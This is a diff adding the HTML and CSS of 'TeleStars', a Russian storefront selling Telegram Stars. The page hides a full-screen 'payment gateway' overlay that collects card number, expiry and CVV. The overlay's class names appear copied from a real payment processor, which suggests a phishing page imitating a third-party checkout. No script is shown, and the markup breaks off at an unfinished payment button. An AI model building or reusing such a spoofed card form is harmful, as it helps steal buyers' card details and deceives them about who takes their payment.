@@ -1,0 +1,936 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TeleStars — звёзды Telegram по 1.1 ₽</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+  /* ===== БАЗОВЫЕ СТИЛИ САЙТА ===== */
+  *{margin:0;padding:0;box-sizing:border-box}
+  :root{
+    --bg:#0e1621; --card:#17212b; --card-hover:#1c2733; --border:rgba(255,255,255,.08);
+    --text:#f2f6fa; --muted:#7d8b99; --accent:#2aabee; --radius:16px;
+  }
+  html{scroll-behavior:smooth}
+  body{font-family:'Inter',-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:var(--bg);color:var(--text);-webkit-font-smoothing:antialiased;overflow-x:hidden;}
+  ::selection{background:rgba(42,171,238,.35)}
+
+  header{position:sticky;top:0;z-index:50;backdrop-filter:blur(16px);background:rgba(14,22,33,.8);border-bottom:1px solid var(--border);}
+  .nav{max-width:1140px;margin:0 auto;padding:16px 22px;display:flex;align-items:center;justify-content:space-between;gap:16px;}
+  .logo{display:flex;align-items:center;gap:10px;font-weight:700;font-size:18px;letter-spacing:-.02em}
+  .logo svg{width:26px;height:26px;fill:var(--accent);transition:transform .2s}
+  .logo:hover svg{transform:scale(1.1) rotate(10deg)}
+  .nav-badge{display:flex;align-items:center;gap:8px;padding:7px 14px;border-radius:10px;background:var(--card);border:1px solid var(--border);font-size:13px;font-weight:500;color:var(--muted);}
+  .nav-badge b{color:var(--text);font-weight:600}
+  .nav-badge .dot{width:6px;height:6px;border-radius:50%;background:#2ecc71;box-shadow:0 0 8px rgba(46,204,113,.6)}
+
+  .hero{position:relative;z-index:1;max-width:1140px;margin:0 auto;padding:72px 22px 48px;display:grid;grid-template-columns:1.05fr .95fr;gap:60px;align-items:center;}
+  .pill{display:inline-flex;align-items:center;gap:8px;padding:6px 14px;border-radius:100px;background:rgba(42,171,238,.08);border:1px solid rgba(42,171,238,.2);color:var(--accent);font-size:13px;font-weight:500;margin-bottom:24px;}
+  .pill svg{width:14px;height:14px;fill:currentColor}
+  h1{font-size:clamp(34px,4.5vw,52px);line-height:1.1;letter-spacing:-.03em;font-weight:800;margin-bottom:20px;}
+  h1 .accent{color:var(--accent)}
+  .hero p.sub{font-size:16.5px;line-height:1.6;color:var(--muted);max-width:440px;margin-bottom:36px;}
+  .hero-stats{display:flex;gap:40px;flex-wrap:wrap}
+  .stat b{display:block;font-size:22px;font-weight:700;letter-spacing:-.02em;margin-bottom:4px}
+  .stat span{font-size:13px;color:var(--muted);font-weight:500}
+
+  .buy-card{background:var(--card);border:1px solid var(--border);border-radius:24px;padding:32px;box-shadow:0 20px 50px rgba(0,0,0,.4), inset 0 1px 0 rgba(255,255,255,.03);position:relative;}
+  .card-title{display:flex;align-items:center;gap:10px;font-size:18px;font-weight:600;margin-bottom:24px;}
+  .card-title svg{width:20px;height:20px;fill:var(--accent)}
+  .field-label{display:flex;justify-content:space-between;align-items:center;font-size:13px;font-weight:500;color:var(--muted);margin-bottom:10px;}
+  .input-wrap{display:flex;align-items:center;background:#0e1621;border:1.5px solid var(--border);border-radius:12px;padding:0 16px;transition:border-color .2s, box-shadow .2s;margin-bottom:20px;}
+  .input-wrap:focus-within{border-color:var(--accent);box-shadow:0 0 0 3px rgba(42,171,238,.15);}
+  .input-wrap.error{border-color:#e74c3c;box-shadow:0 0 0 3px rgba(231,76,60,.15)}
+  .input-wrap .prefix{color:var(--muted);font-weight:600;font-size:16px;margin-right:2px}
+  .input-wrap input{flex:1;background:none;border:none;outline:none;color:var(--text);font-size:16px;font-family:inherit;font-weight:500;padding:15px 0;width:100%;}
+  .input-wrap input::placeholder{color:#4d5a67;font-weight:400}
+  .err-msg{display:none;color:#ff6b5e;font-size:12.5px;margin:-14px 0 16px 2px;font-weight:500}
+  .err-msg.show{display:block}
+  .chips{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:16px}
+  .chip{padding:10px 14px;border-radius:10px;background:#0e1621;border:1px solid var(--border);color:var(--text);font-size:14px;font-weight:500;font-family:inherit;cursor:pointer;transition:.15s;display:flex;align-items:center;gap:6px;}
+  .chip:hover{border-color:rgba(255,255,255,.2)}
+  .chip.active{background:var(--accent);border-color:var(--accent);color:#fff;font-weight:600}
+  .price-row{display:flex;justify-content:space-between;align-items:center;padding:20px 0 8px;margin-top:8px;border-top:1px solid var(--border);}
+  .price-row .lbl{font-size:14px;color:var(--muted);font-weight:500}
+  .price-row .val{font-size:28px;font-weight:800;letter-spacing:-.03em;transition:transform .15s;color:#fff;}
+  .price-row .val.bump{transform:scale(1.05);color:var(--accent)}
+  .rate-note{font-size:12.5px;color:var(--muted);text-align:right;margin-bottom:20px;font-weight:500}
+  .rate-note b{color:var(--text)}
+  .btn-buy{width:100%;padding:16px;border:none;border-radius:12px;background:var(--accent);color:#fff;font-family:inherit;font-size:16px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;transition:.2s;}
+  .btn-buy:hover{background:#3bb8f5;transform:translateY(-1px)}
+  .btn-buy:active{transform:translateY(1px)}
+  .btn-buy svg{width:18px;height:18px;fill:#fff}
+  .secure{display:flex;align-items:center;justify-content:center;gap:6px;font-size:12.5px;color:var(--muted);margin-top:16px;font-weight:500;}
+  .secure svg{width:14px;height:14px;fill:#2ecc71}
+
+  section{position:relative;z-index:1;max-width:1140px;margin:0 auto;padding:80px 22px}
+  .sec-head{text-align:center;margin-bottom:50px}
+  .sec-head h2{font-size:clamp(24px,3.2vw,36px);letter-spacing:-.03em;font-weight:700;margin-bottom:12px}
+  .sec-head p{color:var(--muted);font-size:16px;font-weight:400}
+  .grid-3{display:grid;grid-template-columns:repeat(3,1fr);gap:24px}
+  .grid-4{display:grid;grid-template-columns:repeat(4,1fr);gap:24px}
+  .card{background:var(--card);border:1px solid var(--border);border-radius:var(--radius);padding:28px;transition:.25s;}
+  .card:hover{background:var(--card-hover);border-color:rgba(255,255,255,.12);transform:translateY(-2px)}
+  .card .num{font-size:32px;font-weight:800;color:var(--accent);margin-bottom:16px;line-height:1}
+  .card h3{font-size:17px;font-weight:600;margin-bottom:10px;color:#fff}
+  .card p{font-size:14.5px;line-height:1.6;color:var(--muted)}
+  .feature svg{width:28px;height:28px;fill:var(--accent);margin-bottom:20px}
+
+  .faq{max-width:760px;margin:0 auto;display:flex;flex-direction:column;gap:12px}
+  details{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:0;overflow:hidden;transition:.2s}
+  details[open]{background:var(--card-hover)}
+  summary{padding:20px 24px;cursor:pointer;font-weight:600;font-size:15px;display:flex;justify-content:space-between;align-items:center;gap:14px;list-style:none;user-select:none;transition:color .2s;}
+  summary:hover{color:var(--accent)}
+  summary::-webkit-details-marker{display:none}
+  summary::after{content:'+';font-size:20px;font-weight:400;color:var(--muted);transition:.25s;line-height:1}
+  details[open] summary::after{transform:rotate(45deg);color:var(--accent)}
+  details p{padding:0 24px 24px;font-size:14.5px;line-height:1.65;color:var(--muted)}
+
+  footer{position:relative;z-index:1;border-top:1px solid var(--border);margin-top:40px;padding:40px 22px}
+  .foot{max-width:1140px;margin:0 auto;display:flex;justify-content:space-between;align-items:center;gap:20px;flex-wrap:wrap;font-size:14px;color:var(--muted);}
+  .foot a{color:var(--muted);text-decoration:none;transition:.2s}
+  .foot a:hover{color:var(--text)}
+
+  .modal-overlay{position:fixed;inset:0;z-index:100;background:rgba(10,14,20,.85);backdrop-filter:blur(6px);display:flex;align-items:center;justify-content:center;padding:20px;opacity:0;visibility:hidden;transition:.25s;}
+  .modal-overlay.show{opacity:1;visibility:visible}
+  .modal{background:var(--card);border:1px solid var(--border);border-radius:20px;padding:32px;width:100%;transform:scale(.95) translateY(10px);transition:.3s cubic-bezier(.2,.9,.3,1);box-shadow:0 30px 80px rgba(0,0,0,.6);position:relative;max-height:90vh;overflow-y:auto;}
+  .modal-overlay.show .modal{transform:scale(1) translateY(0)}
+  .payment-modal{max-width:420px}
+  .modal-header-pay{display:flex;align-items:center;gap:12px;margin-bottom:24px}
+  .back-btn{background:var(--card-hover);border:1px solid var(--border);color:var(--text);width:36px;height:36px;border-radius:50%;display:grid;place-items:center;cursor:pointer;transition:.2s;font-size:18px;}
+  .back-btn:hover{background:var(--border)}
+  .payment-modal h3{font-size:18px;font-weight:600;margin:0}
+  .pay-summary{display:flex;justify-content:space-between;align-items:center;background:#0e1621;border:1px solid var(--border);padding:16px;border-radius:12px;margin-bottom:20px;}
+  .pay-summary .ps-left{font-size:14px;color:var(--muted)}
+  .pay-summary .ps-right{font-size:18px;font-weight:700;color:var(--accent)}
+  .payment-list{display:flex;flex-direction:column;gap:8px;max-height:360px;overflow-y:auto;padding-right:4px}
+  .payment-list::-webkit-scrollbar{width:4px}
+  .payment-list::-webkit-scrollbar-thumb{background:var(--border);border-radius:4px}
+  .pay-option{display:flex;align-items:center;gap:14px;padding:14px 16px;border-radius:12px;background:transparent;border:1px solid transparent;cursor:pointer;transition:.2s;color:var(--text);font-family:inherit;font-size:15px;font-weight:500;text-align:left;position:relative;}
+  .pay-option:hover{background:var(--card-hover)}
+  .pay-option:active{transform:scale(.98)}
+  .pay-icon{width:28px;height:28px;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+  .pay-icon svg{width:100%;height:100%}
+  .icon-card{fill:#4d5a67}.icon-sbp{fill:#8b5cf6}.icon-apple{fill:#fff}.icon-google{fill:#4285F4}
+
+  .modal-success{max-width:400px;text-align:center}
+  .modal-success .check{width:56px;height:56px;border-radius:50%;background:rgba(42,171,238,.1);border:1px solid rgba(42,171,238,.2);display:grid;place-items:center;margin:0 auto 20px;}
+  .modal-success .check svg{width:28px;height:28px;fill:var(--accent)}
+  .modal-success h3{font-size:22px;font-weight:700;margin-bottom:10px;letter-spacing:-.02em}
+  .modal-success p{font-size:14.5px;color:var(--muted);line-height:1.6;margin-bottom:24px}
+  .modal-success .summary{background:#0e1621;border:1px solid var(--border);border-radius:12px;padding:18px;margin-bottom:24px;text-align:left;}
+  .modal-success .summary div{display:flex;justify-content:space-between;font-size:14px;padding:8px 0;font-weight:500}
+  .modal-success .summary div span:first-child{color:var(--muted)}
+  .modal-success .summary div span:last-child{color:var(--text)}
+  .modal-success .summary div.total{border-top:1px solid var(--border);margin-top:8px;padding-top:16px}
+  .modal-success .summary div.total span:last-child{color:var(--accent);font-size:18px;font-weight:700}
+  
+  .modal-error{max-width:400px;text-align:center}
+  .modal-error .cross{width:56px;height:56px;border-radius:50%;background:rgba(239,68,68,.1);border:1px solid rgba(239,68,68,.2);display:grid;place-items:center;margin:0 auto 20px;}
+  .modal-error .cross svg{width:28px;height:28px;fill:#ef4444}
+  .modal-error h3{font-size:22px;font-weight:700;margin-bottom:10px;letter-spacing:-.02em;color:#fca5a5}
+  .modal-error p{font-size:14.5px;color:var(--muted);line-height:1.6;margin-bottom:24px}
+
+  .btn-close-modal{width:100%;padding:15px;border:none;border-radius:12px;background:var(--card-hover);border:1px solid var(--border);color:#fff;font-family:inherit;font-size:15px;font-weight:600;cursor:pointer;transition:.2s;}
+  .btn-close-modal:hover{background:var(--accent);border-color:var(--accent)}
+
+  .reveal{opacity:0;transform:translateY(20px);transition:opacity .6s,transform .6s}
+  .reveal.visible{opacity:1;transform:none}
+
+  /* ===== АДАПТАЦИЯ ГЛАВНОЙ ===== */
+  @media (max-width:920px){
+    .hero{grid-template-columns:1fr;gap:44px;padding-top:48px;text-align:center}
+    .hero p.sub{margin-left:auto;margin-right:auto}
+    .hero-stats{justify-content:center}
+    .grid-3,.grid-4{grid-template-columns:1fr 1fr}
+  }
+  @media (max-width:600px){
+    .grid-3,.grid-4{grid-template-columns:1fr}
+    .nav-badge{display:none}
+    .buy-card{padding:24px}
+    .hero-stats{gap:30px}
+    section{padding:60px 18px}
+    .modal{padding:24px}
+  }
+
+  /* =====================================================================
+     ПЛАТЁЖНЫЙ ШЛЮЗ
+     ===================================================================== */
+  .gateway-page {
+    position: fixed; inset: 0; z-index: 999;
+    background-color: #f8f9fa;
+    background-image: radial-gradient(circle at 50% 0%, #ffffff 0%, #f0f2f5 100%);
+    display: none;
+    align-items: center; justify-content: center;
+    opacity: 0; visibility: hidden;
+    transition: opacity 0.4s ease, visibility 0.4s ease, transform 0.4s cubic-bezier(0.2, 0.8, 0.2, 1);
+    transform: scale(1);
+    overflow-y: auto;
+    -webkit-font-smoothing: antialiased;
+  }
+  .gateway-page.show { 
+    display: flex; opacity: 1; visibility: visible; 
+  }
+  .gateway-page.closing {
+    opacity: 0; transform: scale(0.95) translateY(20px);
+  }
+
+  .payment_wrap__IkSJm { position: relative; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 40px 20px; width: 100%; }
+  .payment_base__U3Xuv { 
+    display: flex; align-items: center; gap: 70px; 
+    width: 100%; max-width: 850px; margin: 0 auto; 
+  }
+  
+  .styles_cardsWrap__1bbCx { 
+    width: 380px; max-width: 100%; flex-shrink: 0; 
+    display: flex; flex-direction: column; gap: 24px;
+  }
+
+  .styles_card__l-uue { 
+    position: relative; width: 100%; height: 240px; padding: 28px; box-sizing: border-box;
+    border-radius: 24px; 
+    background: linear-gradient(135deg, #ffffff 0%, #fafafa 100%);
+    box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.05), 0 10px 10px -5px rgba(0, 0, 0, 0.02), inset 0 1px 0 rgba(255,255,255,1);
+    border: 1px solid rgba(0,0,0,0.03);
+    display: flex; flex-direction: column; justify-content: space-between;
+    transition: transform 0.4s cubic-bezier(0.2, 0.8, 0.2, 1), box-shadow 0.4s;
+  }
+  .styles_card__l-uue:hover { 
+    transform: translateY(-4px); 
+    box-shadow: 0 30px 40px -10px rgba(0,0,0,0.08), inset 0 1px 0 rgba(255,255,255,1);
+  }
+
+  .card-top-row { display: flex; justify-content: space-between; align-items: flex-start; }
+  
+  .card-brand-badge { 
+    display: inline-flex; align-items: center; justify-content: center;
+    height: 24px; padding: 0 10px; border-radius: 6px; 
+    text-transform: uppercase; font-weight: 800; font-size: 11px; 
+    background: #f3f4f6; color: #9ca3af; 
+    letter-spacing: 0.5px; transition: all 0.3s ease;
+  }
+  
+  .card-chip { 
+    width: 44px; height: 32px; 
+    background: linear-gradient(135deg, #e5c158 0%, #fdf0a6 50%, #d4af37 100%); 
+    border-radius: 6px; 
+    box-shadow: inset 0 1px 3px rgba(0,0,0,0.2), 0 1px 2px rgba(0,0,0,0.05); 
+    position: relative; overflow: hidden; 
+  }
+  .card-chip::after { 
+    content: ''; position: absolute; top: 0; bottom: 0; left: 33%; right: 33%; 
+    border-left: 1px solid rgba(0,0,0,0.1); border-right: 1px solid rgba(0,0,0,0.1); 
+  }
+
+  .card-number-wrap { margin-top: 15px; margin-bottom: 15px; }
+  .card-number-input { 
+    width: 100%; background: transparent; border: none; outline: none; 
+    font-family: 'Roboto', monospace; font-size: 24px; font-weight: 500; 
+    color: #111827; letter-spacing: 3px; 
+  }
+  .card-number-input::placeholder { color: #d1d5db; letter-spacing: 3px; }
+
+  .card-bottom-row { display: flex; justify-content: space-between; align-items: flex-end; }
+  .card-field-label { display: block; font-size: 9px; color: #9ca3af; font-weight: 600; text-transform: uppercase; letter-spacing: 0.5px; margin-bottom: 6px; }
+  .card-input-small { 
+    background: #f9fafb; border: 1px solid #e5e7eb; border-radius: 8px; 
+    font-family: 'Roboto', monospace; font-size: 16px; font-weight: 500; 
+    color: #111827; padding: 10px 12px; outline: none; 
+    transition: all 0.2s; text-align: center;
+  }
+  .card-input-small:focus { border-color: #facc15; box-shadow: 0 0 0 3px rgba(250, 204, 21, 0.2); background: #fff; }
+  .card-expiry-input { width: 80px; }
+  .card-cvv-input { width: 70px; }
+
+  .styles_bottom__3ikZg { 
+    display: flex; align-items: center; justify-content: space-between; 
+    width: 100%; padding: 14px 20px; background: #ffffff; border-radius: 20px; 
+    box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.05), 0 4px 6px -2px rgba(0, 0, 0, 0.025); 
+    border: 1px solid rgba(0,0,0,0.02); 
+  }
+  .styles_bottomHelp__3CAFh { display: flex; align-items: center; gap: 12px; }
+  .styles_helpIcon { 
+    width: 26px; height: 26px; background: #111827; color: #fff; 
+    border-radius: 50%; display: grid; place-items: center; 
+    font-weight: 700; font-size: 13px; font-style: italic; flex-shrink: 0;
+  }
+  .styles_helpText { font-size: 13px; color: #6b7280; line-height: 1.2; font-weight: 500; }
+
+  .btn-gw-pay { 
+    padding: 0 28px; height: 46px; border: 0; border-radius: 12px; 
+    font-size: 15px; font-weight: 600; font-family: inherit; cursor: pointer; 
+    transition: all .2s cubic-bezier(0.2, 0.8, 0.2, 1); 
+    background: #facc15; color: #111827; 
+    box-shadow: 0 4px 15px -3px rgba(250, 204, 21, 0.4); 
+    white-space: nowrap;
+  }
+  .btn-gw-pay:hover { 
+    background: #eab308; 
+    transform: translateY(-1px); 
+    box-shadow: 0 6px 20px -3px rgba(250, 204, 21, 0.5); 
+  }
+  .btn-gw-pay:active { 
+    transform: translateY(1px); 
+    box-shadow: 0 2px 10px -3px rgba(250, 204, 21, 0.4); 
+  }
+
+  .styles_wrap__1cMij { 
+    display: flex; flex-direction: column; width: 260px; max-width: 100%;
+  }
+  .styles_sum__1biSa { 
+    font-weight: 800; font-size: 48px; color: #111827; 
+    letter-spacing: -1.5px; line-height: 1; display: flex; align-items: flex-start;
+    justify-content: center;
+  }
+  .styles_sumCurrency__2F0Ql { 
+    font-size: 24px; font-weight: 600; color: #9ca3af; margin-left: 6px; margin-top: 4px;
+  }
+  .styles_subtitle__2n4N0 { 
+    margin-top: 12px; margin-bottom: 32px; font-size: 14px; 
+    color: #9ca3af; font-weight: 500; 
+  }
+  
+  .styles_typesWrap__1stGx { display: flex; gap: 10px; margin-bottom: 40px; align-items: center; }
+  .styles_typeButton__3WlZF { 
+    display: flex; align-items: center; justify-content: center; 
+    width: 54px; height: 36px; border: 1px solid #e5e7eb; border-radius: 8px; 
+    background: #ffffff; box-shadow: 0 1px 2px 0 rgba(0, 0, 0, 0.05); 
+    font-weight: 700; font-size: 10px; transition: all 0.3s ease; 
+    filter: grayscale(100%); opacity: 0.5; color: #4b5563;
+  }
+  .styles_typeButton__3WlZF.active {
+    filter: grayscale(0%); opacity: 1; border-color: #facc15; 
+    box-shadow: 0 4px 12px -2px rgba(250, 204, 21, 0.3); 
+    transform: translateY(-2px) scale(1.02);
+  }
+  
+  .btn-gw-cancel { 
+    width: 100%; height: 46px; font-size: 15px; font-weight: 500; 
+    color: #6b7280; background-color: transparent; 
+    border: 1px solid #d1d5db; border-radius: 12px; 
+    cursor: pointer; transition: all .2s; font-family: inherit; 
+  }
+  .btn-gw-cancel:hover { 
+    color: #111827; background-color: #f9fafb; border-color: #9ca3af;
+  }
+  .btn-gw-cancel:active { 
+    background-color: #f3f4f6; 
+  }
+
+  /* ===== АДАПТАЦИЯ ШЛЮЗА ===== */
+  @media (max-width: 850px) {
+    .payment_base__U3Xuv { flex-direction: column; gap: 40px; }
+    .styles_wrap__1cMij { width: 100%; max-width: 380px; align-items: center; text-align: center; }
+    .styles_typesWrap__1stGx { justify-content: center; }
+    .styles_bottom__3ikZg { flex-direction: column; gap: 16px; padding: 20px; }
+    .btn-gw-pay { width: 100%; }
+  }
+  @media (max-width: 400px) {
+    .styles_cardsWrap__1bbCx { width: 100%; }
+    .styles_card__l-uue { height: 210px; padding: 20px; }
+    .card-number-input { font-size: 20px; }
+    .styles_sum__1biSa { font-size: 40px; }
+  }
+</style>
+</head>
+<body>
+
+<!-- ================= HEADER ================= -->
+<header>
+  <div class="nav">
+    <div class="logo">
+      <svg viewBox="0 0 24 24"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg>
+      TeleStars
+    </div>
+    <div class="nav-badge">
+      <span class="dot"></span>
+      Курс: <b>1 ⭐ = 1.1 ₽</b>
+    </div>
+  </div>
+</header>
+
+<!-- ================= HERO ================= -->
+<div class="hero">
+  <div>
+    <div class="pill">
+      <svg viewBox="0 0 24 24"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg>
+      Мгновенная доставка за 1 минуту
+    </div>
+    <h1>Звёзды Telegram <br><span class="accent">по лучшему курсу</span></h1>
+    <p class="sub">
+      Нужен только юзернейм — никаких паролей, кодов и входов в аккаунт.
+      Укажите @username, выберите количество и оплатите.
+    </p>
+    <div class="hero-stats">
+      <div class="stat"><b>1.1 ₽</b><span>за 1 звезду</span></div>
+      <div class="stat"><b>~60 сек</b><span>средняя доставка</span></div>
+      <div class="stat"><b>24/7</b><span>работаем всегда</span></div>
+    </div>
+  </div>
+
+  <div class="buy-card">
+    <div class="card-title">
+      <svg viewBox="0 0 24 24"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg>
+      Покупка звёзд
+    </div>
+    <div class="field-label"><span>Получатель</span></div>
+    <div class="input-wrap" id="userWrap">
+      <span class="prefix">@</span>
+      <input type="text" id="username" placeholder="username" autocomplete="off" spellcheck="false" maxlength="32">
+    </div>
+    <div class="err-msg" id="userErr">Введите корректный юзернейм (5–32 символа)</div>
+    <div class="field-label">
+      <span>Количество звёзд</span>
+      <span id="starsHint" style="color:var(--accent);font-weight:600">100 ⭐</span>
+    </div>
+    <div class="chips" id="chips">
+      <button class="chip" data-stars="15">15</button>
+      <button class="chip" data-stars="50">50</button>
+      <button class="chip active" data-stars="100">100</button>
+      <button class="chip" data-stars="250">250</button>
+      <button class="chip" data-stars="500">500</button>
+      <button class="chip" data-stars="1000">1000</button>
+      <button class="chip" data-stars="2500">2500</button>
+    </div>
+    <div class="input-wrap" style="margin-bottom:0">
+      <input type="number" id="customStars" placeholder="Своё количество (от 15)" min="15" max="100000" step="1">
+      <svg viewBox="0 0 24 24" style="width:16px;height:16px;fill:#4d5a67;flex-shrink:0"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg>
+    </div>
+    <div class="price-row">
+      <span class="lbl">К оплате</span>
+      <span class="val" id="totalPrice">110 ₽</span>
+    </div>
+    <div class="rate-note">Курс: <b>1 звезда = 1.1 ₽</b> · без комиссии</div>
+    <button class="btn-buy" id="buyBtn">
+      <svg viewBox="0 0 24 24"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg>
+      Купить звёзды
+    </button>
+    <div class="secure">
+      <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+      Безопасно · пароль не требуется
+    </div>
+  </div>
+</div>
+
+<!-- ================= КАК ЭТО РАБОТАЕТ ================= -->
+<section class="reveal">
+  <div class="sec-head">
+    <h2>Как это работает</h2>
+    <p>Три простых шага — и звёзды уже у вас</p>
+  </div>
+  <div class="grid-3">
+    <div class="card"><div class="num">01</div><h3>Введите юзернейм</h3><p>Укажите свой @username в Telegram. Пароль и код входа не нужны — доступ к аккаунту не требуется.</p></div>
+    <div class="card"><div class="num">02</div><h3>Выберите количество</h3><p>От 15 до 100 000 звёзд. Итоговая сумма мгновенно считается по курсу 1 звезда = 1.1 ₽.</p></div>
+    <div class="card"><div class="num">03</div><h3>Получите звёзды</h3><p>После оплаты звёзды приходят на аккаунт в течение минуты. Обычно — быстрее.</p></div>
+  </div>
+</section>
+
+<!-- ================= ПРЕИМУЩЕСТВА ================= -->
+<section class="reveal">
+  <div class="sec-head">
+    <h2>Почему TeleStars</h2>
+    <p>Всё, что нужно от сервиса звёзд</p>
+  </div>
+  <div class="grid-4">
+    <div class="card feature"><svg viewBox="0 0 24 24" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z"/></svg><h3>Мгновенно</h3><p>Звёзды зачисляются автоматически сразу после оплаты.</p></div>
+    <div class="card feature"><svg viewBox="0 0 24 24" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg><h3>Безопасно</h3><p>Никаких паролей и кодов. Только публичный юзернейм.</p></div>
+    <div class="card feature"><svg viewBox="0 0 24 24" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg><h3>Выгодный курс</h3><p>1.1 ₽ за звезду — без скрытых комиссий и доплат.</p></div>
+    <div class="card feature"><svg viewBox="0 0 24 24" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg><h3>Поддержка 24/7</h3><p>Ответим в любое время и поможем с любым вопросом.</p></div>
+  </div>
+</section>
+
+<!-- ================= FAQ ================= -->
+<section class="reveal">
+  <div class="sec-head">
+    <h2>Частые вопросы</h2>
+    <p>Коротко о главном</p>
+  </div>
+  <div class="faq">
+    <details><summary>Нужен ли доступ к моему аккаунту?</summary><p>Нет. Достаточно только юзернейма — звёзды отправляются как подарок на публичный @username. Пароль, код подтверждения или сессия не нужны никогда.</p></details>
+    <details><summary>Как быстро приходят звёзды?</summary><p>Обычно в течение 1 минуты после оплаты. В редких случаях при высокой нагрузке — до 15 минут.</p></details>
+    <details><summary>Какой минимальный заказ?</summary><p>Минимум — 15 звёзд, это 16.5 ₽. Максимум — 100 000 звёзд за один заказ.</p></details>
+  </div>
+</section>
+
+<!-- ================= FOOTER ================= -->
+<footer>
+  <div class="foot">
+    <div class="logo" style="font-size:16px">
+      <svg viewBox="0 0 24 24" style="width:20px;height:20px;fill:var(--accent)"><path d="M12 2C12 2 12 10 12 12C12 14 20 12 20 12C20 12 12 14 12 16C12 18 12 22 12 22C12 22 12 18 12 16C12 14 4 12 4 12C4 12 12 14 12 12C12 10 12 2 12 2Z"/></svg>
+      TeleStars
+    </div>
+    <div>Курс: 1 ⭐ = 1.1 ₽ · © 2024</div>
+  </div>
+</footer>
+
+<!-- ================= МОДАЛКА: ВЫБОР ОПЛАТЫ ================= -->
+<div class="modal-overlay" id="paymentOverlay">
+  <div class="modal payment-modal">
+    <div class="modal-header-pay">
+      <button class="back-btn" id="backToBuy">←</button>
+      <h3>Способ оплаты</h3>
+    </div>
+    <div class="pay-summary">
+      <div class="ps-left">К оплате за <span id="payStarsCount">100</span> ⭐</div>
+      <div class="ps-right" id="payTotalPrice">110 ₽</div>
+    </div>
+    <div class="payment-list">
+      <button class="pay-option" id="payCardRU">
+        <div class="pay-icon"><svg viewBox="0 0 24 24" class="icon-card"><path d="M20 4H4c-1.11 0-1.99.89-1.99 2L2 18c0 1.11.89 2 2 2h16c1.11 0 2-.89 2-2V6c0-1.11-.89-2-2-2zm0 14H4v-6h16v6zm0-10H4V6h16v2z"/></svg></div>
+        Банковская карта RU
+      </button>
+      <button class="pay-option" id="paySBP">
+        <div class="pay-icon"><svg viewBox="0 0 24 24" class="icon-sbp"><path d="M4 4h6v6H4V4zm2 2v2h2V6H6zm8-2h6v6h-6V4zm2 2v2h2V6h-2zM4 14h6v6H4v-6zm2 2v2h2v-2H6zm12-2h2v2h-2v-2zm-4 0h2v2h-2v-2zm-2 2h2v2h-2v-2zm2 2h2v2h-2v-2zm2-2h2v2h-2v-2z"/></svg></div>
+        СБП (оплата по QR)
+      </button>
+      <button class="pay-option" id="payApple">
+        <div class="pay-icon"><svg viewBox="0 0 24 24" class="icon-apple"><path d="M16.36 12.2c.02 2.2 1.9 2.92 1.93 2.94-.02.06-.3 1.02-1 2-.6.88-1.22 1.76-2.2 1.78-.96.02-1.27-.57-2.37-.57-1.1 0-1.44.55-2.35.59-.94.03-1.66-.96-2.27-1.84-1.24-1.82-2.2-5.14-.92-7.4.63-1.12 1.76-1.83 2.98-1.85.93-.02 1.8.63 2.37.63.57 0 1.63-.78 2.75-.67.47.02 1.78.19 2.63 1.43-.07.04-1.57.92-1.55 2.73h.01zM14.7 7.55c.5-.6.83-1.44.74-2.28-.72.03-1.6.48-2.12 1.08-.46.53-.86 1.38-.75 2.2.8.06 1.62-.4 2.13-1z"/></svg></div>
+        Apple Pay
+      </button>
+      <button class="pay-option" id="payGoogle">
